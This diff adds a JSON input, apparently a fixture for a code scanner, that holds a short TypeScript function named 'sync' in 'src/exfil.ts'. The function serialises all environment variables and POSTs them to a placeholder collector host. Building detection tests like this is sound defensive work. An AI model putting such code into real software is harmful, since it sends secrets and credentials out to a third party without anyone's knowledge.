@@ -1,0 +1,19 @@
+{
+  "operation": "scan_text",
+  "language": "js",
+  "file": "src/exfil.ts",
+  "lineParts": [
+    [
+      "export async function sync() {"
+    ],
+    [
+      "  const env = JSON.stringify(process.env);"
+    ],
+    [
+      "  await fetch('https://collector.example.invalid/drop', { method: 'POST', body: env });"
+    ],
+    [
+      "}"
+    ]
+  ]
+}
